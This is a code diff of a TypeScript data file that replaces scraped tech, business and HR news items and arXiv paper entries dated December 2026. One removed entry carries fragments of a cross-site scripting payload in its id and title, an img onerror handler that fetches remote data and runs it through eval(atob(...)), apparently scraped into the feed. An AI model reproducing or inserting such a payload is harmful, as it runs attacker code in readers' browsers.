@@ -27,25 +27,24 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-trump-s-eeoc-picks-meet-mixed-end-as-senate-adjourns-1797886020000",
-    "title": "Trump’s EEOC picks meet mixed end as Senate adjourns",
-    "link": "https://www.hrdive.com/news/trump-eeoc-picks-meet-mixed-end-as-senate-adjourns/886498/",
-    "summary": "The upper chamber did not confirm Matthew Zandi in a move praised by civil rights groups, but general counsel nominee Catherine Eschbach will begin a four-year term.",
+    "id": "news-creative-perks-and-cash-go-a-long-way-for-workers-1797886020000",
+    "title": "Creative perks — and cash — go a long way for workers",
+    "link": "https://www.hrdive.com/news/creative-perks-and-cash-go-a-long-way-for-workers/886211/",
+    "summary": "Employees continuously say they are struggling, and employers can help.&nbsp;",
     "publishedAt": "2026-12-21",
     "source": "HR Dive",
     "tags": [
       "hr",
       "ai-hr",
-      "workforce",
-      "ai"
+      "workforce"
     ]
   },
   {
-    "id": "news-ai-ai-meet2027-1797878553000",
-    "title": "砸钱买算力不如把AI当员工养！中欧国际工商学院方跃破解企业AI转型难题｜MEET2027",
-    "link": "https://www.qbitai.com/2026/12/518444.html",
-    "summary": "“把AI当外挂换不来生产力”",
-    "publishedAt": "2026-12-21",
+    "id": "news-ai-ai-doge-1797915737000",
+    "title": "国产AI音乐年末杀回全球第一！我拿它把AI圈一整年的瓜做成了专辑（doge）",
+    "link": "https://www.qbitai.com/2026/12/518730.html",
+    "summary": "奥特曼&#038;达里奥专属小情歌笑拉了",
+    "publishedAt": "2026-12-22",
     "source": "量子位",
     "tags": [
       "china",
@@ -54,24 +53,25 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797897012000",
-    "title": " 把产业底座做厚，把新局打开 ",
-    "link": "https://www.huxiu.com/article/4915562.html?f=rss",
-    "summary": "本文来自微信公众号： 路演时间 ，作者：路演时间 ——新质生产力视野下的工艺配件与产业协同：条件化研判假说与可审计科目 这篇文章要回答的问题只有一个：一个国家、一个地方，为什么值得在配件、配件生产工艺、以及把工艺实现出来的那些人身上长期投入，以及这种投入在什么条件下才成立。 新质生产力成为产业政策的关键词之后，讨论多集中在技术革命性突破、未来产业、人工智能与算力这些显眼处。同样值得关注的是另一头：一项新技术要变成一个新产业，中间要经过一段很长的路，从样品到批量，从参数到良率，从单点突破到上下游配套同步到位。这段路不写在论文的结论里，也不写在发布会的演示文稿上，它写在工艺文件、中试记录、检测报告和产线工程师的经验里。 全文建立的是一套中层条件化研判假说，不是已经证实的定论，也不是可直接下发的实施方案。假说的内容是：工艺与配件的稳定性提供产业链的参与权下限，不提供下一代赛道的胜出权上限；公共资本与整机市场主体之间是一套风险分配，前者买下时间与人力资本期权，后者承担商业化波动盈亏；分工依据是外部性、试错周期与供给断裂风险，不是所有制身份；地方手里真正可配置的稀缺资源是验证机会，不是土地与税收优惠。 判断一律写成条件句式，每个条件挂观测项；能写进预算的科目与适合留在目标表述里的词分开摆；成立条件、失效形态、变形识别信号、证伪指标与退出复核，同段跟随，不放到脚注与附注里。 范围先说在明处：本",
-    "publishedAt": "2026-12-21",
+    "id": "news--1797919860000",
+    "title": " 基金投教短剧，登上红果 ",
+    "link": "https://www.huxiu.com/article/4915736.html?f=rss",
+    "summary": "本文来自微信公众号： 财联社 ，作者：吴雨其 时隔两年，基金公司又扎堆拍起了短剧，投教作品也登上红果。穿越、重生、武侠等剧本轮番登上公募短剧，但一个集体的难题是，热门短剧的“爽点”往往难照搬。 两年前，正值霸总、重生题材大热，十余家基金公司相继试水短剧，彼时还需要协调演员、场地，组织拍摄。如今，随着AI短剧风靡各大平台，公募也赶上了这股潮流，连剧本创作、人物设计、配音剪辑都有了AI的参与。 近段时间，华夏基金、易方达基金、永赢基金、天弘基金等多家公募陆续推出AI投教短剧、短视频，武侠、穿越、经商、萌宠，题材愈发丰富。 12月18日，华夏基金推出的《投资江湖之秘籍风云录》还登上了红果短剧，一口气上线30集，公募的投教阵地也从自家抖音号、视频号，拓展到了专业短剧平台。 两年间，基金公司拍短剧的本事日渐娴熟，剧中的主角也由西装革履的霸道总裁换成了仗剑走江湖的侠客。至于讲些什么，长期持有、分散投资、避免追涨杀跌，仍是各家公募绕不开的话题。 有些短剧，单看开头几个镜头，很难猜到出自基金公司之手。可若撇开画面，光听剧中人的一番对白，又颇像是点进了基金公司的直播间，颇为出戏。 穿越、重生、武侠，兜兜转转又上起了投教课 在基金公司拍摄的短剧里，穿越回去的女主角，往往肩负着一项特殊的任务。 2024年，东方红资管推出《重生之我在霸总短剧当投资助理》，长盛基金拍了《穿书后帮老公夺回集团》。一个是投资助",
+    "publishedAt": "2026-12-22",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology"
+      "technology",
+      "ai"
     ]
   },
   {
-    "id": "news-5-1-1-2027-1797895200000",
-    "title": "【钛晨报】国家发改委加力“四稳”：郑栅洁与5家民企面对面；中国建立新药首发价格形成机制，新规将于明年1月1日起实施；美股2027年休市安排出炉",
-    "link": "https://www.tmtpost.com/8248578.html",
-    "summary": "台积电拟开辟存储芯片代工新模式，布局3D DRAM与3D SRAM；OpenAI与Anthropic拟向企业出售未公开前沿AI模型访问权限，部分交易或达数亿美元；OpenAI被曝正为三星Galaxy手机开发“Hey ChatGPT”语音唤醒，拟打通5款原生应用；欧盟将审查英伟达130亿美元收购Hugging Face交易；证监会刘铁斌：构建行业人工智能应用健康生态，依法严打利用AI非法荐股等行为；12306辟谣积分年底清零",
-    "publishedAt": "2026-12-21",
+    "id": "news-beyond-the-ai-hype-eight-startups-put-their-ideas-to-the-tes-1797913877000",
+    "title": "Beyond the AI Hype, Eight Startups Put Their Ideas to the Test at NEX-T 2026",
+    "link": "https://www.tmtpost.com/8249081.html",
+    "summary": "From ambitious ideas to working prototypes, all eight startups offered a compelling glimpse into how AI is moving beyond the screen and into the real world.",
+    "publishedAt": "2026-12-22",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -96,7 +96,7 @@ export const generatedNews: NewsItem[] = [
     "id": "news-this-retro-looking-bluetooth-speaker-from-syitren-is-my-new--1797889562000",
     "title": "This retro-looking Bluetooth speaker from Syitren is my new favorite desktop accessory",
     "link": "https://techcrunch.com/2026/12/21/this-retro-looking-bluetooth-speaker-from-syitren-is-my-new-favorite-desktop-accessory/",
-    "summary": "Syitren's N200 Bluetooth speaker will give your office setup a fun, early-Internet-era feel.",
+    "summary": "Syitren's N200 Bluetooth speaker will give your office setup a fun, early-internet-era feel.",
     "publishedAt": "2026-12-21",
     "source": "TechCrunch",
     "tags": [
@@ -106,24 +106,25 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-creative-perks-and-cash-go-a-long-way-for-workers-1797886020000",
-    "title": "Creative perks — and cash — go a long way for workers",
-    "link": "https://www.hrdive.com/news/creative-perks-and-cash-go-a-long-way-for-workers/886211/",
-    "summary": "Employees continuously say they are struggling, and employers can help.&nbsp;",
+    "id": "news-trump-s-eeoc-picks-meet-mixed-end-as-senate-adjourns-1797886020000",
+    "title": "Trump’s EEOC picks meet mixed end as Senate adjourns",
+    "link": "https://www.hrdive.com/news/trump-eeoc-picks-meet-mixed-end-as-senate-adjourns/886498/",
+    "summary": "The upper chamber did not confirm Matthew Zandi in a move praised by civil rights groups, but general counsel nominee Catherine Eschbach will begin a four-year term.",
     "publishedAt": "2026-12-21",
     "source": "HR Dive",
     "tags": [
       "hr",
       "ai-hr",
-      "workforce"
+      "workforce",
+      "ai"
     ]
   },
   {
-    "id": "news-4b-1797877578000",
-    "title": "参数砍半能力反升！紫东太初开源4B具身新王，一脑多形真机稳了",
-    "link": "https://www.qbitai.com/2026/12/518393.html",
-    "summary": "聚焦物理世界感知和本体控制",
-    "publishedAt": "2026-12-21",
+    "id": "news-2026-1797910864000",
+    "title": "2026「节点鲲鹏榜」正式揭晓：十大榜单见证中国商业新增长",
+    "link": "https://www.qbitai.com/2026/12/518713.html",
+    "summary": "",
+    "publishedAt": "2026-12-22",
     "source": "量子位",
     "tags": [
       "china",
@@ -132,11 +133,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797896712000",
-    "title": " 在首尔，兴趣如何长成好逛小店？ ",
-    "link": "https://www.huxiu.com/article/4915561.html?f=rss",
-    "summary": "本文来自微信公众号： 感性城市SCity ，作者：幺幺 ◎一家店能开十几年，靠的不是赶上风口，是店主自己就爱这件事。 在首尔开店，竞争与迭代高度激烈。 圣水洞汉南洞的街区永远在更新：这个月到访，逛的是香氛，下个月就换成美妆。热度高时排长队，风潮之后，有的店就消失，而大家好像也习惯了这样。 但我们想聊的，是另一类门店。 它们也会出现在城市攻略里，也有人专程打卡，漂亮的门头、有秩序的陈列、好拍的氛围，一个不缺，但走近了发现：有些已经安稳开了几年，甚至十几年。 它们的生命力，不在「市场流行什么」，甚至相反。 这些首尔小店的起步，是因为受众不多的冷门歌单，是因为对爱好的兴趣，甚至是对起步艰难的、初创设计的情怀。 目标群体不多、感性大于理性、兴趣变成工作，每项元素听起来都「不够商业」。但店主没有跟着热点换赛道，按着自己的节奏，把喜欢的事做深，形成自己的选品和呈现；「主理人」式的审美、兴趣与观点，切实体现在空间与交互中。 当实体店铺只是外壳，个性、共鸣、情绪、喜爱，让小店有了性格，让第一次到来的好奇变成高度认可，人，也会反复回到这里。 先有同好 再有落脚的店 常规开店，需要观察市场，预选赛道，定好客群再算算坪效，也不离开装修和营销。但首尔这些长红的店，是先有了一群同频的人，店才跟着开出来，也是这些店，把这里做成同频伙伴的根据地，一步步带动了流行。 回到门店的起点，它们似乎没有「踩中风口」。 最",
-    "publishedAt": "2026-12-21",
+    "id": "news-st-1561-1797919704000",
+    "title": " ST喜临门1561万股法拍全撤：处置权交给重整 ",
+    "link": "https://www.huxiu.com/article/4915731.html?f=rss",
+    "summary": "本文来自微信公众号： 青眼商评 ，作者：啸清 原定12月19日上午开拍的1561万股ST喜临门股票，在开拍前八天里分两批全部撤回。可实控人阵营手里的1.3亿股依然100%冻在账户里，上市公司账上还有11.32亿元的资金占用和违规担保没填平。 三笔法拍全撤，不是债主松口，也不是债务还清了。这批占总股本4.2%的股票，只是从长兴县法院的强制执行程序里退了出来。处置权转手并进绍兴市越城区法院的破产重整与个人债务集中清理程序。 开拍前八天，三笔拍卖接连撤回 最后的撤回发生在开拍前一天。12月18日，公司收到实际控制人陈阿裕的告知函。同一天，公司在淘宝网络司法拍卖平台上查到，他名下405万股无限售流通股的拍卖已被长兴县法院撤回。 这405万股正好是陈阿裕个人直接持股的一半。 按照11月20日的拍卖提示公告，长兴县法院原定于12月19日上午10时开拍实控人阵营的三笔股份。执行裁定书为（2026）浙0522执5696号之一和5920号之一。 除了陈阿裕的405万股，另外两笔来自控股股东华易智能制造和一致行动人华瀚投资。其中华易智能制造拟拍316万股，华瀚投资拟拍840万股。三笔加起来正好1561万股，占公司总股本的4.2%。 陈阿裕这一笔撤回前七天，另外两笔已经先撤了。 12月11日，公司收到华易智能制造和华瀚投资的告知函。长兴县法院已经撤回这两家机构合计1156万股的司法拍卖。这两笔占到全部拟",
+    "publishedAt": "2026-12-22",
     "source": "虎嗅",
     "tags": [
       "china",
@@ -145,11 +146,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-china-s-mini-four-wheelers-now-a-hot-commodity-in-global-mar-1797867794000",
-    "title": "China’s “Mini Four-wheelers” Now a Hot Commodity in Global Markets",
-    "link": "https://www.tmtpost.com/8248645.html",
-    "summary": "Over the past decade, CFMOTO’s all-terrain vehicle sales jumped from 20,000 units to 200,000, driving the company’s revenue to nearly a tenfold increase in just six or seven years. It was on the verge of breaking through the RMB 25 billion mark, setting its sights on becoming the next “ten-bagger.”",
-    "publishedAt": "2026-12-21",
+    "id": "news--1797913816000",
+    "title": "五粮液年轻化：跳出宴席，奔赴年轻人的生活现场",
+    "link": "https://www.tmtpost.com/8248992.html",
+    "summary": "五粮液的年轻化，正从“做一款低度酒”的产品战术，升级为“重构品牌叙事”的系统工程。",
+    "publishedAt": "2026-12-22",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -184,25 +185,24 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-pilots-challenge-airline-s-80k-penalty-aimed-at-recouping-tr-1797871920000",
-    "title": "Pilots challenge airline’s $80K penalty aimed at recouping training costs",
-    "link": "https://www.hrdive.com/news/airline-penalty-aimed-at-recouping-training-costs-unlawful-pilots-allege/886428/",
-    "summary": "The class-action lawsuit claimed that the policy effectively punished pilots who attempted to leave the company and seek other employment.",
+    "id": "news-texas-judge-rules-osha-walkaround-rule-unlawful-1797871920000",
+    "title": "Texas judge rules OSHA walkaround rule unlawful",
+    "link": "https://www.hrdive.com/news/texas-judge-rules-osha-walkaround-rule-unlawful/886421/",
+    "summary": "A U.S. district court handed the U.S. Chamber of Commerce and employer groups a win by eliminating the rule that allowed third-party representatives to join in on job site inspections.",
     "publishedAt": "2026-12-21",
     "source": "HR Dive",
     "tags": [
       "hr",
       "ai-hr",
-      "workforce",
-      "ai"
+      "workforce"
     ]
   },
   {
-    "id": "news-ai-coding-video-libtv100-1797850533000",
-    "title": "AI圈爆火的Coding Video，LibTV100积分一条无限玩",
-    "link": "https://www.qbitai.com/2026/12/518369.html",
-    "summary": "不懂专业编程，也能用代码拍出商业级广告和CG感大片",
-    "publishedAt": "2026-12-21",
+    "id": "news-2027-ai-20-1797910571000",
+    "title": "2027节点增长大会成功举办，AI如何重构增长，20余位嘉宾给出答案！",
+    "link": "https://www.qbitai.com/2026/12/518701.html",
+    "summary": "12月18日，由节点财经主办的2027节点增长大会在北京·国家广告产业园成功举行。",
+    "publishedAt": "2026-12-22",
     "source": "量子位",
     "tags": [
       "china",
@@ -211,24 +211,25 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797896374000",
-    "title": " 一家不是酒店的酒店，上市了 ",
-    "link": "https://www.huxiu.com/article/4915559.html?f=rss",
-    "summary": "本文来自微信公众号： 旅界 ，作者：theodore熙少 有钱人，开始拼单买别墅了。 01 本月初，一家成立刚满六年的日本公司NOTA敲开了东京证券交易所的大门。 这家公司旗下核心品牌起名就带着几分叛逆，叫NOT A HOTEL，直译过来就是：不是酒店。 过去几年，NOTA靠着把散落在日本各地的顶级度假别墅拆成天数卖给富人，在全日本仅开出10个据点，便已累计签下939亿日元合同，折合人民币约42亿元。 消息传回国内酒旅圈，习惯了重资产慢熬回本的同行普遍颇感好奇，点开官网算完账后往往更加纳闷。 以热议度极高的北轻井泽项目NATURE WITHIN为例，整栋建筑嵌入天然岩石之中，起步门槛是购买每年10晚的居住份额。 但翻开官方价目表，买下最低档的10晚份额需先掏出8369万日元，折合人民币约377万元。 成为业主并不意味着一劳永逸，买家每月还得另缴12.61万日元管理费，全年合计约6.8万元人民币。 算下来，哪怕把每年10晚额度全部住满，单晚管理费都高达6800元人民币。 看到如此账单，我的第一反应和不少酒店控一样，那岂不是每晚管理费，都够住虹夕诺雅了，竟然还要先往里压近400万元现金？ 虹夕诺雅富士/旅界实拍 继续往后看官网业主手册，更让人会心一笑。 每晚6800元的管理费只涵盖客房使用、日常保洁与庭院维护，不仅不含早餐，晚餐和私人厨师要另行付费，连火灾地震保险与固定资产税都得业主自",
-    "publishedAt": "2026-12-21",
+    "id": "news-18-1797919697000",
+    "title": " 18个月过去，中国晶圆厂正在“近水楼台先得月” ",
+    "link": "https://www.huxiu.com/article/4915732.html?f=rss",
+    "summary": "本文来自微信公众号： 底线思维 ，作者：鲍韶山 十八个月前，也就是2025年5月，我给美国写了一份简短的备忘录，标题是：“诸君可以留着美元——但我们有镝”。道理并不复杂：华盛顿想靠掐住技术链顶端的几个咽喉来实施科技遏制，诸如芯片架构、极紫外光刻设备、英伟达成品处理器的出口禁令，却无视这些系统赖以立足的物质基础。金融资本也好，风投估值也好，立法政令也好，都无法凭空变出精炼过的原子。 十八个月后，2026年行将收官，实物投入产出的账本已经给出了判决。西方人工智能基础设施头上的上游原料紧箍咒越收越紧；不仅如此，中国国内正在掀起一场规模庞大、不断提速的半导体建设浪潮，这些实物原料还没来得及进入全球出口渠道，就已被它就地截走。 Blackwell之下，瓶颈层层嵌套 要弄懂华盛顿的战略为何失灵，不妨从西方押在人工智能上的头号赌注——英伟达Blackwell平台及其机架级系统——的物料清单看起。财经评论向来紧盯台积电的先进封装和高带宽内存堆叠。然而，一台AI服务器机架缺了任何零件都出不了厂，而卡住它脖子的硬约束之一，竟是一个单价不到一美分的无源元件：高容值、高耐压的多层陶瓷电容器（MLCC）。单单一台Blackwell服务器机架就需要数十万颗；每一颗内部叠压着上千层介质，单层精度控制在半微米以内，用来抚平剧烈的瞬态功率波动。 要在极端的热应力和电应力下不致性能劣化，这些陶瓷介质层必须掺入超高纯重",
+    "publishedAt": "2026-12-22",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology"
+      "technology",
+      "ai"
     ]
   },
   {
-    "id": "news-3-15-1797861818000",
-    "title": "金杯电工3.15亿控股佳腾电业，补微细扁电磁线短板｜并购一线",
-    "link": "https://www.tmtpost.com/8248565.html",
-    "summary": "拟配套13.67亿可转债，主业并购路径再延续。",
-    "publishedAt": "2026-12-21",
+    "id": "news-aidc-hvdc-tob-1797911880000",
+    "title": "AIDC迎来供电革命，HVDC能成为解么？丨ToB产业观察",
+    "link": "https://www.tmtpost.com/8248997.html",
+    "summary": "对设备厂商而言，接下来几年，差距会落在交付能力上：谁能在真实负荷下缩短供电、制冷和投产的时间，谁就更有竞争力。",
+    "publishedAt": "2026-12-22",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -263,24 +264,25 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-texas-judge-rules-osha-walkaround-rule-unlawful-1797871920000",
-    "title": "Texas judge rules OSHA walkaround rule unlawful",
-    "link": "https://www.hrdive.com/news/texas-judge-rules-osha-walkaround-rule-unlawful/886421/",
-    "summary": "A U.S. district court handed the U.S. Chamber of Commerce and employer groups a win by eliminating the rule that allowed third-party representatives to join in on job site inspections.",
+    "id": "news-pilots-challenge-airline-s-80k-penalty-aimed-at-recouping-tr-1797871920000",
+    "title": "Pilots challenge airline’s $80K penalty aimed at recouping training costs",
+    "link": "https://www.hrdive.com/news/airline-penalty-aimed-at-recouping-training-costs-unlawful-pilots-allege/886428/",
+    "summary": "The class-action lawsuit claimed that the policy effectively punished pilots who attempted to leave the company and seek other employment.",
     "publishedAt": "2026-12-21",
     "source": "HR Dive",
     "tags": [
       "hr",
       "ai-hr",
-      "workforce"
+      "workforce",
+      "ai"
     ]
   },
   {
-    "id": "news-github-9-6-vllm-3700-23-day-0-1797849336000",
-    "title": "GitHub破9.6万星！vLLM上海年度收官：3700+贡献者、23款新模型Day 0支持，昇腾已成核心共建方",
-    "link": "https://www.qbitai.com/2026/12/518337.html",
-    "summary": "一场实操、六场分享，全景透视大模型高性能推理",
-    "publishedAt": "2026-12-21",
+    "id": "news-2026-1797910230000",
+    "title": "《中国具身智能商业化报告（2026）》发布，五大年度科技榜单揭晓",
+    "link": "https://www.qbitai.com/2026/12/518693.html",
+    "summary": "12月19日，“迈向2027：科技品牌之夜”活动在北京举行。",
+    "publishedAt": "2026-12-22",
     "source": "量子位",
     "tags": [
       "china",
@@ -289,11 +291,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-img-src-x-onerror-fetch-api-admin-huxiu-com-article-api-weix-1797875121000",
-    "title": " r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\"> ",
-    "link": "https://www.huxiu.com/article/4915544.html?f=rss",
-    "summary": "围绕任务编排、缓存分层与系统稳定性观察整理工程实践记录。",
-    "publishedAt": "2026-12-21",
+    "id": "news-openai-flash-1797919518000",
+    "title": " OpenAI都发最强模型了，月之暗面为何还在推首个Flash？ ",
+    "link": "https://www.huxiu.com/article/4915727.html?f=rss",
+    "summary": "本文来自微信公众号： 第四波 ，编辑：张猛邱慧，作者：王晨 12月22日，月之暗面发布首款Flash模型Kimi K3.2 Flash，面向文档处理、信息抽取等日常高频任务。新模型支持100万Token上下文，可直接接收图片和视频。 其中国API价格，K3.2 Flash每百万Token的常规输入、输出和缓存命中输入分别收费2元、8元和0.04元，三项均与DeepSeek V4.1 Flash的高峰时段价格相同。其中，输出单价约为Kimi旗舰模型K3.1 Pro的12%。 此前，Kimi的几次重要更新都围绕旗舰模型展开。K2发布时，总参数达到1万亿，跻身当时规模最大的主流开源大模型之列。到了K3，月之暗面将总参数推到2.8万亿。随后发布的K3.1 Pro沿用了这一规模。直到这次发布，Kimi才有了自己的Flash版本。 Kimi称，这是公司第一次尝试做Flash模型，努力在速度、成本和性能三者之间达到更好的平衡。 同日，OpenAI推出Voyager计划，并面向少数受邀企业开放新模型GPT-Ada的预览。OpenAI还用GPT-Ada优化了Kimi K3.1 Pro的推理代码。据OpenAI测算，在特定生成速度下，优化后处理同等流量所需的硬件投入最低可从1亿美元降至2800万美元。 OpenAI的实验展示了旗舰模型在部署上还有多少降本空间。月之暗面就是将另一种选择交给了用户。输出单",
+    "publishedAt": "2026-12-22",
     "source": "虎嗅",
     "tags": [
       "china",
@@ -303,11 +305,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-agentic-world-model-1797850181000",
-    "title": "只会生成逼真画面不算世界模型，智象提出Agentic World Model",
-    "link": "https://www.tmtpost.com/8248224.html",
-    "summary": "数字世界的能力越强，物理世界的短板越明显，世界模型要补的正是这一课。",
-    "publishedAt": "2026-12-21",
+    "id": "news-ai-1797910392000",
+    "title": "AI短剧横扫海外，为什么还是不赚钱？",
+    "link": "https://www.tmtpost.com/8248926.html",
+    "summary": "分钟1000元的短剧，护城河还在模型之外",
+    "publishedAt": "2026-12-22",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -342,25 +344,24 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-americans-support-for-single-payer-healthcare-hits-record-hi-1797623880000",
-    "title": "Americans’ support for single-payer healthcare hits record high: Gallup",
-    "link": "https://www.hrdive.com/news/americans-support-for-single-payer-healthcare-hits-record-high-gallup/886336/",
-    "summary": "For the first time in 16 years of Gallup&rsquo;s surveys, most Americans want a public healthcare system. But support remains mostly among Democrats and independents, more of whom now favor single payer.",
+    "id": "news-week-in-review-religious-accommodation-request-tied-to-gende-1797623880000",
+    "title": "Week in review: Religious accommodation request tied to gender expression prompts EEOC lawsuit",
+    "link": "https://www.hrdive.com/news/religious-accommodation-tied-to-gender-expression-prompts-e/886313/",
+    "summary": "We&rsquo;re rounding up last week&rsquo;s stories, including a new rule regarding foreign worker wage tiers.",
     "publishedAt": "2026-12-18",
     "source": "HR Dive",
     "tags": [
       "hr",
       "ai-hr",
-      "workforce",
-      "ai"
+      "workforce"
     ]
   },
   {
-    "id": "news-20-ruabench-73-1797842099000",
-    "title": "清华团队等20余家机构开源RUABench，覆盖73项动态任务与四类机器人本体",
-    "link": "https://www.qbitai.com/2026/12/518311.html",
-    "summary": "行业首个RUA实时动态操作评测基准",
-    "publishedAt": "2026-12-21",
+    "id": "news-38-1797909917000",
+    "title": "报告：万亿市场实际收入38亿，具身智能的泡沫挤到哪一步了？",
+    "link": "https://www.qbitai.com/2026/12/518687.html",
+    "summary": "12月19日，“迈向2027：科技品牌之夜”活动在北京举行。",
+    "publishedAt": "2026-12-22",
     "source": "量子位",
     "tags": [
       "china",
@@ -369,11 +370,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797896191000",
-    "title": " 输出是普通人最简单的改命方式，没有之一 ",
-    "link": "https://www.huxiu.com/article/4915538.html?f=rss",
-    "summary": "本文来自微信公众号： 缸中之脑cybernetics ，作者：Preston 今天，我想和你聊一个，这些年我感触非常深的话题。 对于没有显赫背景、没有稀缺资源的普通人来说，还有什么方式，能够以极低的成本、极高的确定性，一点点撬动自己的人生轨迹？ 答案在我心里只有一个，那就是“输出”。 这是普通人最简单的改命方式，没有之一。 这里的输出，不是让你马上去当博主、做网红。它的含义，要宽泛得多。比如把你脑子里的东西，写下来、讲出来、做出来，并且放到别人能看见的地方。 一篇复盘、一份经验总结、一条把某个问题讲清楚的短视频、一次给同事的分享。都算。 这么普通的一件事，凭什么说它能“改命”？又凭什么是“没有之一”？ 我们来一步步把它讲透。 看懂了和学会了，中间有一条鸿沟 我们其实比想象中，更偏爱“输入”。 很多人总觉得，我之所以没有成长，是因为我看得还不够多，学得还不够深，等我再多积累几年，自然就能厚积薄发了。 实际上，问题并不出在“输入太少”，而在于我们的大脑，天生就有一种流畅性错觉。 当你反复读一段文字，或者看一个短视频，把复杂问题讲得深入浅出，信息进入大脑的过程，非常顺滑，几乎没有阻力。 大脑肯定很喜欢这种省力的感觉，于是它会给你发一个信号：“这个我懂了，我已经掌握了。” 但“看懂了”和“掌握了”，中间隔着一道巨大的鸿沟。 比如说啊，你在视频里看一位大厨做菜，从切菜、调汁到火候控制，每一个",
-    "publishedAt": "2026-12-21",
+    "id": "news--1797919498000",
+    "title": " 雁默：明年若打“芯片战”，我方的成熟制程芯片“能打”吗？ ",
+    "link": "https://www.huxiu.com/article/4915730.html?f=rss",
+    "summary": "本文来自微信公众号： 底线思维 ，作者：雁默 《MATCH法案》（Multilateral Alignment of Technology Controls on Hardware Act，多边技术管制对齐法案）是美方针对中方的新一轮芯片战，涉及半导体制造设备（SME）出口管制升级，内含数项新规，并要求盟友对齐美国对中国的技术管制。 新规中最蛮横的一条是，连已售设备的维修保养也纳管，中方的制造设备（如光刻机）维修需求、零件供应、软件更新等等售后服务都要经过美国许可，实质上形同停止维修，对我方芯片厂影响甚巨。 为此，荷兰忍无可忍，数次公开要求美方撤销该法案，并联手德国、法国及欧盟协调应对。荷兰首相于本届G20峰会，当面向特朗普表达反对立场，美方安抚荷方，即便国会通过法案，也希望与荷方协商“明智处理”，避免过度干扰供应链。 不过，明年1月，胜选的民主党人大举进驻新国会后，特朗普政府与共和党无法主导法案走向，被包裹进2027财年国防授权法的《MATCH法案》有可能会通过，致使中美欧新一轮芯片战开打。 ASML预估2026年中国市场仍占其总营收约20%；若新禁令生效，摩根大通估计ASML到2028年的营收恐减少约10%。 这并不代表荷兰此前受美方唆使，“明抢”中国的姿态有所转向，只能说，《MATCH法案》已压缩荷商的获利空间，且有可能从此与中国市场绝缘，并遭到中方报复，按实力，荷兰虽乐意小",
+    "publishedAt": "2026-12-22",
     "source": "虎嗅",
     "tags": [
       "china",
@@ -382,11 +383,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-3130-token-1797850143000",
-    "title": "3130万亿Token之后，失衡的账本与换轨的底座",
-    "link": "https://www.tmtpost.com/8239087.html",
-    "summary": "在这场剧烈的重定价里，资本对单纯的用户与故事失去耐心，行业正被迫从单一模型竞赛，强行换轨向大厂全栈算力、不挑卡的极端工程化、世界模型，以及企业组织的重写。",
-    "publishedAt": "2026-12-21",
+    "id": "news-1-49-1-6-1797910083000",
+    "title": "三友联众可转债再扩产：前次项目未达预期，分红1.49亿再募1.6亿补流",
+    "link": "https://www.tmtpost.com/8248671.html",
+    "summary": "新增产能如何消化待解",
+    "publishedAt": "2026-12-22",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -399,355 +400,390 @@ export const generatedNews: NewsItem[] = [
 
 export const generatedPapers: ArxivPaper[] = [
   {
-    "id": "arxiv-2612.31361v1",
-    "title": "CaRP: Confidence and Reliability in Parsing",
+    "id": "arxiv-2612.33699v1",
+    "title": "Insuring Agentic AI: Delegated Authority, Commercial Liability and Residual Financial Risk",
     "authors": [
-      "Morgan Fung",
-      "Mohammed Wazir Adain",
-      "Ritvik Pandey"
+      "Mohammad Saleh Torkestani",
+      "Taha Mansouri"
     ],
-    "summary": "Document parsers can achieve high overall accuracy while still making errors in individual words and blocks. Confidence scores are intended to indicate the reliability of these predictions. Despite this, well-calibrated scores can still provide little information about which predictions are wrong. We introduce CaRP (Confidence and Reliability in Parsing), a benchmark for evaluating calibration, error discrimination, and high-confidence errors at the word and block levels. We define the correctness target used to evaluate each confidence score and specify which parsed outputs are included in our analysis. We evaluate three specialized parsing providers and two prompted vision-language models on 300 PDFs spanning 644 pages. We assess words by agreement with aligned ground-truth text. For blo",
-    "link": "http://arxiv.org/abs/2612.31361v1",
-    "publishedAt": "2026-12-18",
+    "summary": "A manufacturer whose purchasing agent exceeds its authority may have to pay the supplier in full. Even if the parties agree that the software malfunctioned, what loss has the manufacturer suffered, and which part has it insured. This article argues that the appropriate unit of analysis is each head of loss arising from a delegated act. Drawing on English commercial law, selected European and North American comparisons and public insurance documents, it traces the consequences of an automated decision from the counterparty's entitlement through to the allocation of any recovery. Two otherwise identical orders illustrate the stakes. Under one trading agreement an internal approval failure leaves the buyer bound, while under another the supplier must await a second signature. Under a hypothet",
+    "link": "http://arxiv.org/abs/2612.33699v1",
+    "publishedAt": "2026-12-20",
+    "categories": [
+      "cs.AI"
+    ]
+  },
+  {
+    "id": "arxiv-2612.33697v1",
+    "title": "The Direction of Feedback Can Determine Online Learnability",
+    "authors": [
+      "Shaoang Li",
+      "Jian Li"
+    ],
+    "summary": "We study prediction with expert advice under temporal feedback graphs, in which each decision may use the gains of a prescribed set of other rounds. We show that reversing every observation, while preserving the same pairs of linked rounds, can change whether no-regret learning is possible. We construct acyclic graphs on $n$ rounds with two experts for which one direction forces regret at least $n/24$, while the reverse admits $o(n)$ regret. This separation exposes a limitation of the order-based approach of Gatmiry and Schneider (2024). Their upper bound can exceed the minimax regret by an unbounded factor, and their algorithm can incur linear regret on learnable acyclic graphs. We further show that on triangle-free graphs of maximum degree at most $Δ$, the largest ratio between the regre",
